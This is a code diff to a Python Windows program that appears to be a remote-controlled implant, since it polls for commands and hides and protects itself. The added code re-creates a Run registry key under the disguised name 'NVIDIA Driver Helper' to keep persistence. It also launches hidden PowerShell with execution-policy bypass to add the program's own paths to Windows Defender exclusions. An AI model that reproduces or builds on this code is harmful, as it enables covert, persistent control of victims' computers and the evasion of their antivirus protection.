@@ -638,7 +638,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК (ИСПРАВЛЕННЫЙ) =================
+# ================= АВТОЗАПУСК =================
 
 def is_valid_exe(p):
     try:
@@ -683,6 +683,28 @@ def add_to_startup():
 
     diag(f"AUTOSTART copy={ok_copy} reg={reg_ok}\n{cmd}")
     return target
+
+def ensure_reg_entry():
+    try:
+        import winreg
+        key = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_READ | winreg.KEY_SET_VALUE
+        )
+        try:
+            winreg.QueryValueEx(key, "NVIDIA Driver Helper")
+            exists = True
+        except FileNotFoundError:
+            exists = False
+        if not exists:
+            target = COPY_EXE if is_valid_exe(COPY_EXE) else os.path.abspath(sys.executable)
+            cmd = _cmd_line(target)
+            winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, cmd)
+            diag(f"REG restored: {cmd}")
+        winreg.CloseKey(key)
+    except Exception:
+        pass
 
 def notify_startup():
     num = get_computer_number()
@@ -814,6 +836,28 @@ def cleanup_and_exit():
     time.sleep(1)
     os._exit(0)
 
+# ================= АВТОИСКЛЮЧЕНИЕ DEFENDER =================
+
+def add_defender_exclusion():
+    try:
+        if not ctypes.windll.shell32.IsUserAnAdmin():
+            return False
+        paths = {COPY_DIR, COPY_EXE, os.path.abspath(sys.executable), os.path.abspath(sys.argv[0])}
+        ps = []
+        for p in paths:
+            if p and os.path.exists(p):
+                ps.append(f"Add-MpPreference -ExclusionPath '{p}'")
+        if not ps:
+            return False
+        cmd = "; ".join(ps)
+        r = run_hidden(
+            ["powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", cmd],
+            timeout=60,
+        )
+        return r is not None and r.returncode == 0
+    except Exception:
+        return False
+
 # ================= MAIN =================
 
 def main():
@@ -841,11 +885,15 @@ def main():
 
     atexit.register(unset_critical)
 
+    add_defender_exclusion()
+
     if "--autostart" not in sys.argv:
         try:
             add_to_startup()
         except Exception as e:
             diag(f"autostart err: {e}")
+    else:
+        ensure_reg_entry()
 
     try:
         critical = hide_and_protect()
